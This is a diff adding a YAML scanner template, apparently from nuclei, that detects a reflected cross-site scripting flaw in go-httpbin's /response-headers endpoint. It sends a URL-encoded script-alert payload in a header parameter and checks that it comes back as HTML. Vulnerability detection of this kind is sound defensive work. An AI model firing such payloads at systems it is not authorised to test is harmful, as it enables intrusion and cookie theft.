@@ -1,0 +1,36 @@
+id: httpbin-contenttype-xss
+name: HTTPBin - Cross-Site Scripting
+author: ayushxtha
+severity: medium
+description: HTTPBin contains a cross-site scripting vulnerability which can allow an attacker to execute arbitrary script. This can allow the attacker to steal cookie-based authentication credentials and launch other attacks.
+tags:
+- xss
+- httpbin
+- oss
+- vuln
+- nuclei
+references:
+- https://github.com/mccutchen/go-httpbin/security/advisories/GHSA-528q-4pgm-wvg2
+info:
+  cwe-id: CWE-80
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /response-headers?Content-Type=text/html&Server=%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"Server":'
+    - '"<script>alert(document.domain)</script>"'
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
